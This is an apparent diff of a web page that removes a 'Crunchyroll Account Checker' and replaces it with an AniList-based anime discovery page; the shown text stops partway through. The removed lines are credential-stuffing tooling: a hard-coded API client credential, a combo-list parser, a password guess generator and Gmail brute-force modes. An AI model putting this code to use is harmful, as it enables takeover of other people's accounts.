@@ -3,802 +3,691 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Crunchyroll Account Checker</title>
+<title>AniStream — Anime Discovery</title>
 <style>
   :root {
-    --host-fg: #e8e8e8;
-    --host-fg-muted: #9a9a9a;
-    --host-card: #1e1e1e;
-    --host-border: #333;
-    --host-input: #2a2a2a;
+    --bg: #0f1115;
+    --card: #171a21;
+    --card-2: #1e222b;
+    --border: #2a2f3a;
+    --fg: #e8e8e8;
+    --muted: #9aa3b2;
     --accent: #f47521;
+    --accent-2: #ff4d6d;
+    --radius: 12px;
   }
   * { box-sizing: border-box; margin: 0; padding: 0; }
+  html, body { height: 100%; }
   body {
     font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
-    background: transparent;
-    color: var(--host-fg);
-    padding: 16px;
-    max-width: 1100px;
-    margin: 0 auto;
-    line-height: 1.4;
+    background: var(--bg);
+    color: var(--fg);
+    line-height: 1.45;
   }
-  h1 { font-size: 1.4rem; margin-bottom: 12px; color: var(--accent); }
-  h2 { font-size: 0.95rem; margin-bottom: 8px; color: var(--host-fg-muted); text-transform: uppercase; letter-spacing: .5px; }
-  .card {
-    background: var(--host-card);
-    border: 1px solid var(--host-border);
-    border-radius: 10px;
-    padding: 14px;
-    margin-bottom: 12px;
+  a { color: inherit; text-decoration: none; }
+  button, input, select {
+    font-family: inherit; font-size: 0.9rem;
+    background: var(--card-2); color: var(--fg);
+    border: 1px solid var(--border); border-radius: 8px;
+    padding: 8px 10px; outline: none;
   }
-  .row { display: flex; flex-wrap: wrap; gap: 8px; align-items: center; }
-  .grow { flex: 1; min-width: 140px; }
-  input, textarea, select, button {
-    font-family: inherit;
-    font-size: 0.9rem;
-    border-radius: 8px;
-    border: 1px solid var(--host-border);
-    background: var(--host-input);
-    color: var(--host-fg);
-    padding: 8px 10px;
-    outline: none;
+  button { cursor: pointer; font-weight: 600; }
+  input:focus, select:focus { border-color: var(--accent); }
+
+  /* Header */
+  header {
+    position: sticky; top: 0; z-index: 30;
+    background: rgba(15,17,21,0.92);
+    backdrop-filter: blur(8px);
+    border-bottom: 1px solid var(--border);
   }
-  input:focus, textarea:focus, select:focus { border-color: var(--accent); }
-  textarea { width: 100%; min-height: 110px; resize: vertical; font-family: monospace; font-size: 0.82rem; }
-  button {
-    background: var(--accent);
-    color: #fff;
-    border: none;
-    cursor: pointer;
-    font-weight: 600;
-    padding: 8px 14px;
-    transition: opacity .15s;
+  .nav {
+    max-width: 1280px; margin: 0 auto;
+    padding: 12px 16px;
+    display: flex; align-items: center; gap: 12px; flex-wrap: wrap;
   }
-  button:hover { opacity: .85; }
-  button.secondary { background: var(--host-input); color: var(--host-fg); border: 1px solid var(--host-border); }
-  button.danger { background: #b33a3a; }
-  button:disabled { opacity: .4; cursor: not-allowed; }
-  .tabs { display: flex; gap: 4px; margin-bottom: 10px; }
+  .logo {
+    font-weight: 800; font-size: 1.25rem; color: var(--accent);
+    letter-spacing: .5px; white-space: nowrap;
+  }
+  .search-wrap { flex: 1; min-width: 180px; position: relative; }
+  .search-wrap input { width: 100%; padding-left: 34px; }
+  .search-wrap::before {
+    content: "🔍"; position: absolute; left: 10px; top: 50%;
+    transform: translateY(-50%); opacity: .6; font-size: 0.85rem;
+  }
+  .nav-actions { display: flex; gap: 8px; align-items: center; flex-wrap: wrap; }
+
+  /* Layout */
+  main { max-width: 1280px; margin: 0 auto; padding: 20px 16px 60px; }
+
+  .hero {
+    border-radius: var(--radius);
+    padding: 28px;
+    background: var(--card);
+    border: 1px solid var(--border);
+    margin-bottom: 20px;
+    position: relative; overflow: hidden;
+  }
+  .hero h1 { font-size: 1.5rem; margin-bottom: 6px; }
+  .hero p { color: var(--muted); max-width: 720px; font-size: 0.92rem; }
+  .hero .badge {
+    display: inline-block; padding: 3px 10px; border-radius: 20px;
+    background: rgba(244,117,33,.15); color: var(--accent);
+    font-size: 0.72rem; font-weight: 700; letter-spacing: .5px;
+    margin-bottom: 10px; border: 1px solid rgba(244,117,33,.35);
+  }
+
+  .tabs {
+    display: flex; gap: 6px; margin-bottom: 16px; flex-wrap: wrap;
+  }
   .tab {
-    padding: 8px 16px;
-    border-radius: 8px 8px 0 0;
-    cursor: pointer;
-    background: var(--host-input);
-    border: 1px solid var(--host-border);
-    border-bottom: none;
-    font-size: 0.88rem;
-    color: var(--host-fg-muted);
-    user-select: none;
+    padding: 8px 16px; border-radius: 999px;
+    background: var(--card-2); border: 1px solid var(--border);
+    color: var(--muted); font-size: 0.85rem; font-weight: 600;
+    cursor: pointer; user-select: none;
   }
-  .tab.active { background: var(--host-card); color: var(--accent); font-weight: 600; border-color: var(--host-border); }
-  .tab-content { display: none; }
-  .tab-content.active { display: block; }
-  .chip {
-    display: inline-block;
-    padding: 3px 9px;
-    border-radius: 12px;
-    font-size: 0.75rem;
-    background: var(--host-input);
-    border: 1px solid var(--host-border);
-    margin-right: 5px;
-    margin-bottom: 4px;
+  .tab.active { background: var(--accent); color: #fff; border-color: var(--accent); }
+
+  .filters {
+    display: flex; gap: 8px; flex-wrap: wrap; align-items: center;
+    margin-bottom: 16px;
   }
-  .chip.ok { border-color: #3a7a3a; color: #7cd67c; }
-  .chip.bad { border-color: #7a3a3a; color: #e08080; }
-  .chip.warn { border-color: #8a7a2a; color: #d6c67c; }
-  .progress-wrap {
-    height: 10px;
-    background: var(--host-input);
-    border-radius: 6px;
-    overflow: hidden;
-    margin-top: 6px;
-    border: 1px solid var(--host-border);
-  }
-  .progress-bar {
-    height: 100%;
-    width: 0%;
-    background: var(--accent);
-    transition: width .08s linear;
-  }
-  .status { font-size: 0.85rem; color: var(--host-fg-muted); margin-top: 6px; min-height: 1.2em; }
-  .status.error { color: #e08080; }
-  .status.success { color: #7cd67c; }
-  .stats-grid {
+  .filters select { padding: 8px 10px; }
+  .filters .spacer { flex: 1; }
+
+  /* Grid */
+  .grid {
     display: grid;
-    grid-template-columns: repeat(auto-fit, minmax(150px, 1fr));
-    gap: 8px;
+    grid-template-columns: repeat(auto-fill, minmax(170px, 1fr));
+    gap: 14px;
   }
-  .stat {
-    background: var(--host-input);
-    border: 1px solid var(--host-border);
-    border-radius: 8px;
-    padding: 8px 10px;
+  .card {
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: var(--radius);
+    overflow: hidden;
+    cursor: pointer;
+    display: flex; flex-direction: column;
+    transition: transform .15s, border-color .15s;
   }
-  .stat-label { font-size: 0.7rem; text-transform: uppercase; color: var(--host-fg-muted); letter-spacing: .4px; }
-  .stat-value { font-size: 0.95rem; font-weight: 600; margin-top: 2px; word-break: break-all; }
-  .hit-card {
-    background: var(--host-input);
-    border: 1px solid #3a7a3a;
-    border-left: 4px solid var(--accent);
-    border-radius: 10px;
-    padding: 10px 12px;
-    margin-bottom: 8px;
+  .card:hover { transform: translateY(-3px); border-color: var(--accent); }
+  .card .poster {
+    width: 100%;
+    aspect-ratio: 2 / 3;
+    background: var(--card-2);
+    position: relative;
+    overflow: hidden;
   }
-  .hit-line { display: flex; gap: 8px; flex-wrap: wrap; align-items: baseline; font-size: 0.88rem; }
-  .hit-label { color: var(--host-fg-muted); font-size: 0.75rem; text-transform: uppercase; min-width: 70px; }
-  .hit-value { font-weight: 600; word-break: break-all; }
-  .hit-actions { margin-top: 8px; display: flex; gap: 6px; flex-wrap: wrap; }
-  .hit-actions button { padding: 4px 10px; font-size: 0.78rem; }
-  .expiry-red { color: #e08080; }
-  .expiry-green { color: #7cd67c; }
-  #results { max-height: 520px; overflow-y: auto; padding-right: 4px; }
-  #log {
-    font-family: monospace;
-    font-size: 0.78rem;
-    background: var(--host-input);
-    border: 1px solid var(--host-border);
-    border-radius: 8px;
-    padding: 8px;
-    max-height: 180px;
-    overflow-y: auto;
-    white-space: pre-wrap;
-    word-break: break-all;
+  .card .poster img {
+    width: 100%; height: 100%; object-fit: cover; display: block;
   }
-  .control-bar { display: flex; gap: 8px; flex-wrap: wrap; align-items: center; }
-  .control-bar select { padding: 8px; }
-  .muted { color: var(--host-fg-muted); font-size: 0.8rem; }
-  .check-label { display: inline-flex; align-items: center; gap: 5px; font-size: 0.85rem; cursor: pointer; }
-  .check-label input { width: auto; }
-  @media (max-width: 600px) {
-    body { padding: 10px; }
-    .stats-grid { grid-template-columns: 1fr 1fr; }
+  .card .poster .tag {
+    position: absolute; top: 8px; left: 8px;
+    padding: 2px 8px; border-radius: 6px;
+    font-size: 0.68rem; font-weight: 700;
+    background: rgba(0,0,0,.72); color: #fff;
   }
+  .card .poster .tag.adult {
+    background: var(--accent-2); color: #fff;
+  }
+  .card .poster .score {
+    position: absolute; bottom: 8px; right: 8px;
+    padding: 2px 7px; border-radius: 6px;
+    background: rgba(0,0,0,.72); color: #ffd166;
+    font-size: 0.72rem; font-weight: 700;
+  }
+  .card .info { padding: 8px 10px 10px; }
+  .card .title {
+    font-size: 0.82rem; font-weight: 600;
+    display: -webkit-box; -webkit-line-clamp: 2; -webkit-box-orient: vertical;
+    overflow: hidden; min-height: 2.3em;
+  }
+  .card .meta {
+    font-size: 0.7rem; color: var(--muted); margin-top: 4px;
+    display: flex; justify-content: space-between; gap: 6px;
+  }
+
+  /* Loader / empty */
+  .loader, .empty {
+    text-align: center; padding: 40px 16px; color: var(--muted);
+  }
+  .spinner {
+    width: 34px; height: 34px; border-radius: 50%;
+    border: 3px solid var(--border); border-top-color: var(--accent);
+    margin: 0 auto 12px; animation: spin .8s linear infinite;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+
+  .load-more {
+    display: block; margin: 20px auto 0;
+    padding: 10px 24px; border-radius: 999px;
+    background: var(--accent); color: #fff; border: none; font-weight: 700;
+  }
+  .load-more:disabled { opacity: .5; cursor: not-allowed; }
+
+  /* Detail modal */
+  .modal-bg {
+    position: fixed; inset: 0; background: rgba(0,0,0,.75);
+    display: none; align-items: flex-start; justify-content: center;
+    padding: 40px 16px; overflow-y: auto; z-index: 60;
+  }
+  .modal-bg.open { display: flex; }
+  .modal {
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: var(--radius);
+    max-width: 960px; width: 100%;
+    overflow: hidden; position: relative;
+  }
+  .modal .banner {
+    height: 220px; background-size: cover; background-position: center;
+    position: relative;
+  }
+  .modal .banner::after {
+    content: ""; position: absolute; inset: 0;
+    background: linear-gradient(to top, var(--card), transparent 60%);
+  }
+  .modal .close {
+    position: absolute; top: 12px; right: 12px; z-index: 2;
+    width: 34px; height: 34px; border-radius: 50%;
+    background: rgba(0,0,0,.7); color: #fff; border: none;
+    font-size: 1.1rem; font-weight: 800;
+  }
+  .modal-body {
+    padding: 0 22px 22px;
+    display: grid;
+    grid-template-columns: 160px 1fr;
+    gap: 18px;
+    margin-top: -70px;
+    position: relative; z-index: 1;
+  }
+  .modal-body .cover {
+    width: 160px; aspect-ratio: 2/3;
+    border-radius: 10px; object-fit: cover;
+    border: 2px solid var(--border); background: var(--card-2);
+  }
+  .modal-body .detail h2 { font-size: 1.2rem; margin-bottom: 6px; }
+  .modal-body .detail .sub {
+    color: var(--muted); font-size: 0.82rem; margin-bottom: 10px;
+  }
+  .synopsis { font-size: 0.88rem; color: var(--fg); opacity: .9; margin-bottom: 12px; }
+  .genres { display: flex; gap: 6px; flex-wrap: wrap; margin-bottom: 14px; }
+  .genre {
+    font-size: 0.72rem; padding: 3px 9px; border-radius: 12px;
+    background: var(--card-2); border: 1px solid var(--border); color: var(--muted);
+  }
+  .links { display: flex; gap: 8px; flex-wrap: wrap; margin-bottom: 14px; }
+  .link-btn {
+    display: inline-flex; align-items: center; gap: 6px;
+    padding: 7px 12px; border-radius: 8px;
+    background: var(--card-2); border: 1px solid var(--border);
+    font-size: 0.8rem; font-weight: 600; color: var(--fg);
+    transition: border-color .15s;
+  }
+  .link-btn:hover { border-color: var(--accent); color: var(--accent); }
+  .trailer-wrap { margin-top: 10px; }
+  .trailer-wrap iframe {
+    width: 100%; aspect-ratio: 16/9; border-radius: 10px;
+    border: 1px solid var(--border);
+  }
+  @media (max-width: 640px) {
+    .modal-body { grid-template-columns: 1fr; margin-top: -40px; }
+    .modal-body .cover { width: 120px; margin: 0 auto; }
+    .modal-body .detail { text-align: center; }
+    .genres, .links { justify-content: center; }
+  }
+  .toast {
+    position: fixed; bottom: 20px; left: 50%; transform: translateX(-50%);
+    background: var(--card); border: 1px solid var(--border);
+    padding: 10px 18px; border-radius: 10px; font-size: 0.85rem;
+    z-index: 100; opacity: 0; pointer-events: none; transition: opacity .25s;
+  }
+  .toast.show { opacity: 1; }
 </style>
 </head>
 <body>
 
-<h1>🔐 Crunchyroll Account Checker</h1>
+<header>
+  <div class="nav">
+    <div class="logo">🎬 AniStream</div>
+    <div class="search-wrap">
+      <input id="searchInput" placeholder="Search anime...">
+    </div>
+    <div class="nav-actions">
+      <select id="adultToggle" title="Adult filter">
+        <option value="all">All</option>
+        <option value="hide">Hide 18+</option>
+        <option value="only">Only 18+</option>
+      </select>
+    </div>
+  </div>
+</header>
 
-<div class="card">
-  <div class="row" style="margin-bottom:8px">
-    <span class="muted">Live API</span>
-    <div class="grow"></div>
-    <input id="proxy" class="grow" placeholder="CORS proxy prefix or {url}" value="https://corsproxy.io/?url=">
+<main>
+  <section class="hero">
+    <span class="badge">AUTO-LOADED · NO UPLOAD</span>
+    <h1>Discover anime instantly</h1>
+    <p>Catalog, posters, trailers and official streaming links are loaded live from public anime APIs — nothing is stored on your side.</p>
+  </section>
+
+  <div class="tabs" id="tabs">
+    <div class="tab active" data-tab="trending">Trending</div>
+    <div class="tab" data-tab="popular">Popular</div>
+    <div class="tab" data-tab="top">Top Rated</div>
+    <div class="tab" data-tab="new">New / Airing</div>
   </div>
-  <div class="tabs">
-    <div class="tab active" data-tab="list">From list</div>
-    <div class="tab" data-tab="own">Own Gmail</div>
-    <div class="tab" data-tab="auto">Auto generate</div>
-  </div>
-  <div id="tab-list" class="tab-content active">
-    <textarea id="listInput" placeholder="Paste email:password lines here...&#10;Separators: : | ; tab&#10;Or paste a raw URL to fetch"></textarea>
-    <div class="row" style="margin-top:8px">
-      <input id="urlInput" class="grow" placeholder="Paste raw text URL (https://...)">
-      <button id="fetchBtn" class="secondary">Fetch URL</button>
-    </div>
-    <div class="row" style="margin-top:8px">
-      <label class="check-label"><input type="checkbox" id="gmailOnly"> Gmail only</label>
-      <button id="cleanBtn" class="secondary">Clean now</button>
-      <button id="clearListBtn" class="secondary">Clear</button>
-    </div>
-    <div id="chips" class="row" style="margin-top:8px"></div>
-  </div>
-  <div id="tab-own" class="tab-content">
-    <textarea id="ownInput" placeholder="One Gmail per line...&#10;example1@gmail.com&#10;example2@gmail.com"></textarea>
-    <div class="muted" style="margin-top:6px">Each Gmail gets 10,000 real login attempts. On 10,000 failures, moves to the next Gmail.</div>
-  </div>
-  <div id="tab-auto" class="tab-content">
-    <div class="muted">Generates random Gmails (name + digits) and brute-forces them via the live API, endlessly.</div>
-    <div class="row" style="margin-top:8px">
-      <input id="autoName" class="grow" placeholder="Base name (e.g. tanvir.hasan)" value="tanvir.hasan">
-      <input id="autoMin" style="width:90px" placeholder="Min digits" value="1000">
-      <input id="autoMax" style="width:90px" placeholder="Max digits" value="9999">
-    </div>
-  </div>
-  <div class="row" style="margin-top:12px">
-    <input id="triesInput" class="grow" placeholder="Min tries (default 10000, accepts 20000/50000)" value="10000">
-    <select id="speed">
-      <option value="0">Turbo (0ms)</option>
-      <option value="60" selected>Fast (60ms)</option>
-      <option value="250">Normal (250ms)</option>
+
+  <div class="filters">
+    <select id="genreFilter"><option value="">All Genres</option></select>
+    <select id="yearFilter"><option value="">Any Year</option></select>
+    <select id="formatFilter">
+      <option value="">Any Format</option>
+      <option value="TV">TV</option>
+      <option value="MOVIE">Movie</option>
+      <option value="OVA">OVA</option>
+      <option value="ONA">ONA</option>
+      <option value="SPECIAL">Special</option>
     </select>
+    <div class="spacer"></div>
+    <button id="applyBtn">Apply</button>
   </div>
+
+  <div id="status" class="loader">
+    <div class="spinner"></div>
+    Loading anime...
+  </div>
+
+  <div id="grid" class="grid" style="display:none"></div>
+  <button id="loadMoreBtn" class="load-more" style="display:none">Load more</button>
+
+  <div id="empty" class="empty" style="display:none">
+    😢 Nothing found. Try a different search or filter.
+  </div>
+</main>
+
+<div class="modal-bg" id="modalBg">
+  <div class="modal" id="modal"></div>
 </div>
 
-<div class="card">
-  <div class="control-bar">
-    <button id="startBtn">▶ Start</button>
-    <button id="pauseBtn" class="secondary" disabled>⏸ Pause</button>
-    <button id="stopBtn" class="danger" disabled>⏹ Stop</button>
-    <div class="grow"></div>
-    <span id="rateDisplay" class="muted">0 tries/s</span>
-  </div>
-  <div style="margin-top:10px">
-    <div class="row" style="justify-content:space-between">
-      <span id="progressText" class="hit-value">0 / 10,000</span>
-      <span id="currentEmailDisplay" class="muted"></span>
-    </div>
-    <div class="progress-wrap"><div id="progressBar" class="progress-bar"></div></div>
-  </div>
-  <div id="statusLine" class="status"></div>
-</div>
-
-<div class="card">
-  <h2>Stats</h2>
-  <div class="stats-grid">
-    <div class="stat"><div class="stat-label">Current Email</div><div class="stat-value" id="statEmail">—</div></div>
-    <div class="stat"><div class="stat-label">Total Tries</div><div class="stat-value" id="statTries">0</div></div>
-    <div class="stat"><div class="stat-label">Hits</div><div class="stat-value" id="statHits">0</div></div>
-    <div class="stat"><div class="stat-label">Done</div><div class="stat-value" id="statDone">0</div></div>
-    <div class="stat"><div class="stat-label">Rate</div><div class="stat-value" id="statRate">0/s</div></div>
-  </div>
-</div>
-
-<div class="card">
-  <div class="row" style="justify-content:space-between;margin-bottom:8px">
-    <h2 style="margin:0">Results</h2>
-    <div class="row">
-      <button id="exportBtn" class="secondary">Export .txt</button>
-      <button id="clearHitsBtn" class="secondary">Clear hits</button>
-    </div>
-  </div>
-  <div id="results"></div>
-</div>
-
-<div class="card">
-  <h2>Log</h2>
-  <div id="log"></div>
-</div>
+<div class="toast" id="toast"></div>
 
 <script>
 'use strict';
 
-// ---------- Constants ----------
-const CR_API = 'https://www.crunchyroll.com/auth/v1/token';
-const CR_AUTH = 'Basic ' + btoa('t-kdgp2h8c3jub8fn0fq:yfLDfMfrYvKXh4JXS1LEI2cCqu1v5Wan');
-const MIN_TRIES = 10000;
-const ANIME_WORDS = ['naruto','onepiece','bleach','sakura','goku','luffy','ichigo','dragon','titan','attack','jujutsu','demon','slayer','chainsaw','man','spy','family','myhero','academia','hunter','xhunter','tokyo','revengers','death','note','fullmetal','alchemist','sword','art','online','rezero','konosuba','overlord','mushoku','violet','evergarden','yourname','aot','kaguya','shield','hero','rising','bright','fireforce','soul','eater','black','clover','blue','lock','stone','vinland','saga','made','abyss','kenshin','yuri','ice','haikyuu','kuroko','ace','diamond','fairy','tail','deadly','sins','fruits','basket','danmachi','komi','cant','communicate','bocchi','rock','skip','loafer','anime','manga','otaku','senpai','san','kun','sama','crunchyroll','crunchy','roll','premium','fan','megafan','ultra','super','gamer','mega','crfan','stack'];
+// ---------- Config ----------
+const ANILIST_API = 'https://graphql.anilist.co';
+const PER_PAGE = 24;
+const ADULT_GENRE = 'Hentai'; // AniList's adult tag
 
 // ---------- State ----------
-let S = {
-  running: false, paused: false, stopRequested: false,
-  tab: 'list',
-  triesPerEmail: 10000, speedMs: 60,
-  currentEmail: null, attemptCount: 0,
-  totalTries: 0, totalHits: 0, doneCount: 0,
-  hits: [], logLines: [],
-  listPairs: [],
-  rateCount: 0, rateTime: performance.now(),
-  rateTimer: null,
-  // Failure counters for logging
-  fails401: 0, fails403: 0, fails429: 0, failsNet: 0
+const S = {
+  tab: 'trending',
+  page: 1,
+  hasNext: true,
+  loading: false,
+  search: '',
+  genre: '',
+  year: '',
+  format: '',
+  adult: 'all', // all | hide | only
+  items: [],
+  genres: [],
+  years: []
 };
 
 // ---------- DOM ----------
 const $ = id => document.getElementById(id);
-const listInput = $('listInput'), urlInput = $('urlInput'), ownInput = $('ownInput');
-const autoName = $('autoName'), autoMin = $('autoMin'), autoMax = $('autoMax');
-const triesInput = $('triesInput'), speedSel = $('speed'), proxyInput = $('proxy');
-const gmailOnlyChk = $('gmailOnly');
-const startBtn = $('startBtn'), pauseBtn = $('pauseBtn'), stopBtn = $('stopBtn');
-const progressText = $('progressText'), progressBar = $('progressBar');
-const statusLine = $('statusLine'), currentEmailDisplay = $('currentEmailDisplay');
-const statEmail = $('statEmail'), statTries = $('statTries'), statHits = $('statHits'), statDone = $('statDone'), statRate = $('statRate');
-const rateDisplay = $('rateDisplay');
-const resultsEl = $('results'), logEl = $('log'), chipsEl = $('chips');
+const gridEl = $('grid');
+const statusEl = $('status');
+const emptyEl = $('empty');
+const loadMoreBtn = $('loadMoreBtn');
+const modalBg = $('modalBg');
+const modalEl = $('modal');
+const searchInput = $('searchInput');
+const genreFilter = $('genreFilter');
+const yearFilter = $('yearFilter');
+const formatFilter = $('formatFilter');
+const adultToggle = $('adultToggle');
+const applyBtn = $('applyBtn');
+const toastEl = $('toast');
 
 // ---------- Utils ----------
-const sleep = ms => new Promise(r => setTimeout(r, ms));
-const fmt = n => n.toLocaleString('en-US');
-function setStatus(msg, cls) {
-  statusLine.textContent = msg;
-  statusLine.className = 'status' + (cls ? ' ' + cls : '');
-}
-function log(msg) {
-  const line = `[${new Date().toLocaleTimeString()}] ${msg}`;
-  S.logLines.push(line);
-  if (S.logLines.length > 200) S.logLines = S.logLines.slice(-200);
-  logEl.textContent = S.logLines.join('\n');
-  logEl.scrollTop = logEl.scrollHeight;
-}
-function hashCode(str) {
-  let h = 0;
-  for (let i = 0; i < str.length; i++) { h = ((h << 5) - h) + str.charCodeAt(i); h |= 0; }
-  return Math.abs(h);
-}
-function base64Decode(str) {
-  try {
-    str = str.replace(/-/g, '+').replace(/_/g, '/');
-    while (str.length % 4) str += '=';
-    return decodeURIComponent(Array.prototype.map.call(atob(str), c =>
-      '%' + ('00' + c.charCodeAt(0).toString(16)).slice(-2)).join(''));
-  } catch(e) { return null; }
-}
-function decodeJWT(token) {
-  try {
-    const parts = token.split('.');
-    if (parts.length < 2) return null;
-    return JSON.parse(base64Decode(parts[1]));
-  } catch(e) { return null; }
-}
+const fmtNum = n => n.toLocaleString('en-US');
 function esc(s) {
-  return String(s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+  return String(s == null ? '' : s).replace(/[&<>"']/g, c =>
+    ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+}
+function toast(msg) {
+  toastEl.textContent = msg;
+  toastEl.classList.add('show');
+  clearTimeout(toast._t);
+  toast._t = setTimeout(() => toastEl.classList.remove('show'), 2000);
 }
 
-// ---------- Persistence ----------
-function saveState() {
-  try {
-    localStorage.setItem('cr_checker_state', JSON.stringify({
-      hits: S.hits,
-      listInput: listInput.value,
-      ownInput: ownInput.value,
-      urlInput: urlInput.value,
-      proxy: proxyInput.value,
-      autoName: autoName.value
-    }));
-  } catch(e) {}
-}
-function loadState() {
-  try {
-    const d = JSON.parse(localStorage.getItem('cr_checker_state') || '{}');
-    if (Array.isArray(d.hits)) S.hits = d.hits;
-    if (d.listInput) listInput.value = d.listInput;
-    if (d.ownInput) ownInput.value = d.ownInput;
-    if (d.urlInput) urlInput.value = d.urlInput;
-    if (d.proxy) proxyInput.value = d.proxy;
-    if (d.autoName) autoName.value = d.autoName;
-  } catch(e) {}
-}
-
-// ---------- Password Generator ----------
-const SUFFIXES = ['','123','1234','12345','123456','2024','2025','2023','2026','@123','!123','#123','123!','1','12','321','987','007','69','2022','2021','01','02','03','!','@','#','$'];
-const ANIME_SUFFIXES = ['123','!','@','2024','1234','2025','1','12','321','2026','01','007','99'];
-
-function generatePasswords(email, count) {
-  const set = new Set();
-  const result = [];
-  const add = p => {
-    if (p && p.length >= 4 && p.length <= 64 && !set.has(p)) {
-      set.add(p); result.push(p);
-    }
-  };
-  const local = (email.split('@')[0] || 'user');
-  for (const s of SUFFIXES) { if (result.length >= count) break; add(local + s); }
-  for (const s of SUFFIXES) { if (result.length >= count) break; add(local.toLowerCase() + s); }
-  for (const w of ANIME_WORDS) {
-    if (result.length >= count) break;
-    for (const s of ANIME_SUFFIXES) { if (result.length >= count) break; add(w + s); }
-  }
-  for (let i = 0; i < ANIME_WORDS.length && result.length < count; i++) {
-    for (let j = 0; j < ANIME_WORDS.length && result.length < count; j++) {
-      if (i === j) continue;
-      add(ANIME_WORDS[i] + ANIME_WORDS[j]);
-    }
-  }
-  for (const w of ANIME_WORDS) {
-    if (result.length >= count) break;
-    const cap = w.charAt(0).toUpperCase() + w.slice(1);
-    add(cap); add(cap + '123'); add(cap + '!'); add(cap + '2024'); add(cap + '@123');
-  }
-  const chars = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
-  let guard = 0;
-  while (result.length < count && guard < count * 20) {
-    guard++;
-    const len = 8 + Math.floor(Math.random() * 7);
-    let p = '';
-    for (let i = 0; i < len; i++) p += chars[Math.floor(Math.random() * chars.length)];
-    add(p);
-  }
-  return result.slice(0, count);
-}
-
-// ---------- List Cleaner ----------
-function cleanListLines(raw, gmailOnly) {
-  const lines = raw.split(/\r?\n/);
-  const seen = new Set();
-  const valid = [];
-  let total = 0, dups = 0, dropped = 0, nonGmail = 0;
-  const emailRe = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
-  for (let line of lines) {
-    line = line.trim();
-    if (!line) continue;
-    total++;
-    line = line.replace(/^["'<>()\[\]\s]+/, '').replace(/["'<>()\[\]\s]+$/, '');
-    const m = line.match(/[:|;\t]/);
-    let email, pass;
-    if (m) {
-      const i = line.indexOf(m[0]);
-      email = line.slice(0, i).trim();
-      pass = line.slice(i + 1).trim();
-    } else {
-      email = line.trim(); pass = '';
-    }
-    email = email.toLowerCase().replace(/^["'<>()\[\]\s]+/, '').replace(/["'<>()\[\]\s]+$/, '');
-    if (!emailRe.test(email)) { dropped++; continue; }
-    if (pass.length < 4 || pass.length > 64) { dropped++; continue; }
-    if (gmailOnly && !email.endsWith('@gmail.com')) { nonGmail++; continue; }
-    const key = email + ':' + pass;
-    if (seen.has(key)) { dups++; continue; }
-    seen.add(key);
-    valid.push({ email, pass });
-  }
-  return { total, valid: valid.length, dups, dropped, nonGmail, pairs: valid };
-}
-function updateChips() {
-  const raw = listInput.value;
-  if (!raw.trim()) { chipsEl.innerHTML = '<span class="muted">No lines</span>'; S.listPairs = []; return; }
-  const res = cleanListLines(raw, gmailOnlyChk.checked);
-  S.listPairs = res.pairs;
-  chipsEl.innerHTML = `
-    <span class="chip">Total: ${res.total}</span>
-    <span class="chip ok">Valid: ${res.valid}</span>
-    <span class="chip warn">Duplicates: ${res.dups}</span>
-    <span class="chip bad">Dropped: ${res.dropped}</span>
-    ${gmailOnlyChk.checked ? `<span class="chip bad">Non-Gmail: ${res.nonGmail}</span>` : ''}
-    <span class="chip ok">Will check: ${res.pairs.length}</span>
-  `;
-}
-
-// ---------- Rendering ----------
-function renderHits() {
-  resultsEl.innerHTML = '';
-  if (!S.hits.length) {
-    resultsEl.innerHTML = '<div class="muted">No hits yet.</div>';
-    return;
-  }
-  const recent = S.hits.slice(-60);
-  recent.forEach((hit) => {
-    const card = document.createElement('div');
-    card.className = 'hit-card';
-    const expCls = hit.expiry && (new Date(hit.expiry) - Date.now()) < 7*24*3600*1000 ? 'expiry-red' : 'expiry-green';
-    const expTxt = hit.expiry ? new Date(hit.expiry).toLocaleDateString() : '—';
-    card.innerHTML = `
-      <div class="hit-line"><span class="hit-label">Gmail</span><span class="hit-value">${esc(hit.email)}</span></div>
-      <div class="hit-line"><span class="hit-label">Password</span><span class="hit-value">${esc(hit.password)}</span></div>
-      <div class="hit-line"><span class="hit-label">Plan</span><span class="hit-value">${esc(hit.plan || '—')}</span></div>
-      <div class="hit-line"><span class="hit-label">Country</span><span class="hit-value">${esc(hit.country || '—')}</span></div>
-      <div class="hit-line"><span class="hit-label">Found</span><span class="hit-value">${esc(hit.foundAt || '—')}</span></div>
-      <div class="hit-line"><span class="hit-label">Expiry</span><span class="hit-value ${expCls}">${expTxt}</span></div>
-      <div class="hit-actions"><button class="secondary copy-btn">📋 Copy</button></div>
-    `;
-    card.querySelector('.copy-btn').addEventListener('click', () => {
-      navigator.clipboard.writeText(`${hit.email}:${hit.password}`).then(() => {
-        setStatus('Copied ' + hit.email, 'success');
-      }).catch(() => setStatus('Copy failed', 'error'));
-    });
-    resultsEl.appendChild(card);
+// ---------- GraphQL ----------
+async function gql(query, variables) {
+  const res = await fetch(ANILIST_API, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
+    body: JSON.stringify({ query, variables })
   });
-}
-function updateStats() {
-  statEmail.textContent = S.currentEmail || '—';
-  statTries.textContent = fmt(S.totalTries);
-  statHits.textContent = fmt(S.totalHits);
-  statDone.textContent = fmt(S.doneCount);
-}
-function updateProgress() {
-  const tot = S.triesPerEmail || MIN_TRIES;
-  const cur = Math.min(S.attemptCount, tot);
-  progressText.textContent = fmt(cur) + ' / ' + fmt(tot);
-  progressBar.style.width = (cur / tot * 100) + '%';
-  currentEmailDisplay.textContent = S.currentEmail || '';
-}
-function addHit(email, password, info) {
-  const hit = {
-    email, password,
-    plan: info.plan || 'Free',
-    country: info.country || '—',
-    expiry: info.expiry || null,
-    foundAt: new Date().toLocaleString()
-  };
-  S.hits.push(hit);
-  S.totalHits++;
-  saveState();
-  renderHits();
-  updateStats();
-  log(`HIT: ${email}:${password} (${hit.plan}, ${hit.country})`);
